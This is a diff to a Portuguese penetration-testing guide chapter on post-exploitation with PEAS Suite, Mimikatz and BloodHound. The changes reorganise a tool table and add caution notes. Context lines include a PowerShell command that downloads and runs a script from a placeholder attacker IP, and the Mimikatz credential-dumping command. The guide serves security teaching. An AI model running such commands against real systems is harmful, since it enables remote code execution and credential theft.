@@ -6,11 +6,11 @@ description: "Técnicas e ferramentas de pós-exploração, enumeração local e
 
 Uma vez estabelecido o acesso inicial, geralmente restrito a um usuário de baixo privilégio, esta fase concentra-se na enumeração exaustiva do sistema comprometido para identificar vetores de escalonamento (*misconfigurations*, falhas de *kernel*, credenciais em cache) e no *bypass* de mecanismos de controle de acesso, com o objetivo final de obter privilégios administrativos (root/SYSTEM) e mapear a estrutura de confiança do domínio.
 
-| Ferramenta | Camada/escopo principal | Melhor aplicação | Principal cuidado | No Kali |
-| --- | --- | --- | --- | --- |
-| PEAS Suite | Sistema operacional local (Linux e Windows) | Enumerar vetores de escalonamento de privilégios | Grande volume de achados; priorize pelos destaques e valide manualmente | Já vem instalada |
-| Mimikatz | Memória do LSASS no Windows | Demonstrar o risco de credenciais em cache | Requer privilégios administrativos e expõe credenciais reais | Já vem instalada |
-| BloodHound | Grafo de relações do *Active Directory* | Encontrar caminhos de ataque até grupos privilegiados | A coleta enumera o domínio inteiro; os dados coletados são sensíveis | [Instalação avulsa](#63-bloodhound) |
+| Ferramenta | Para que serve | Destaca-se em | Interface | Licença | No Kali |
+| --- | --- | --- | --- | --- | --- |
+| [PEAS Suite](#61-peas-suite-linpeas-winpeas) | Listar configurações inseguras que permitem elevar privilégios em Linux e Windows. | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) | Terminal | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) | Já vem instalada |
+| [Mimikatz](#62-mimikatz) | Demonstrar como credenciais ficam expostas na memória de sistemas Windows. | Demonstrar o risco de credenciais em cache; escopo: memória do LSASS no Windows | Terminal | Livre (CC BY 4.0) | Já vem instalada |
+| [BloodHound](#63-bloodhound) | Visualizar em grafos permissões e relações de risco no *Active Directory*. | Encontrar caminhos de ataque até grupos privilegiados; escopo: grafo de relações do *Active Directory* | Web | Livre (Apache-2.0) | [Instalação avulsa](#63-bloodhound) |
 
 ## 6.1 PEAS Suite (LinPEAS / WinPEAS) — build 2026-07-01 { #61-peas-suite-linpeas-winpeas }
 
@@ -46,6 +46,8 @@ Uma vez estabelecido o acesso inicial, geralmente restrito a um usuário de baix
 **Escolha quando:** quiser um relatório amplo da configuração de uma máquina.
 
 **Prefira outra quando:** precisar entender as permissões de um domínio inteiro: use o [BloodHound](#63-bloodhound).
+
+**Atenção:** Grande volume de achados; priorize pelos destaques e valide manualmente.
 
 **Sintaxe e Comandos Principais:**
 
@@ -107,6 +109,8 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante
 **Escolha quando:** quiser demonstrar, em laboratório, o risco de credenciais na memória.
 
 **Prefira outra quando:** quiser avaliar credenciais em muitas máquinas pela rede: use o [NetExec](05-exploracao-servicos-bancos-dados.md#54-netexec-nxc).
+
+**Atenção:** Requer privilégios administrativos e expõe credenciais reais.
 
 **Sintaxe e Comandos Principais:**
 
@@ -207,6 +211,8 @@ sekurlsa::logonpasswords
 **Escolha quando:** quiser entender permissões e relações de risco no *Active Directory*.
 
 **Prefira outra quando:** só precisar verificar a configuração de uma máquina: use o [PEASS-ng](#61-peas-suite-linpeas-winpeas).
+
+**Atenção:** A coleta enumera o domínio inteiro; os dados coletados são sensíveis.
 
 **Sintaxe e Comandos Principais:**
 
